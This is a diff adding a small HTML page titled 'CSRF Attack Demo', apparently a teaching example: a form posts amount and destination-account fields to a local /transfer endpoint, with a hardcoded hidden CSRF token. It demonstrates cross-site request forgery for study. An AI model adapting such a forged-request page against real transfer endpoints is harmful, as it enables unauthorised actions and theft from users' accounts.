@@ -1,0 +1,21 @@
+<!DOCTYPE html>
+<html lang="en">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>CSRF Attack Demo</title>
+  </head>
+
+  <body>
+    <form action="http://localhost:3000/transfer" method="POST">
+      <h1>CSRF Attack Demo</h1>
+          <input type="hidden" name="_csrf" value="123456abcdef" />     <label
+        >Amount: <input type="text" name="amount" id="amount"
+      /></label>
+          <label
+        >To Account: <input type="text" name="toAccount" id="toAccount"
+      /></label>
+          <button type="submit">Transfer</button>
+    </form>
+  </body>
+</html>
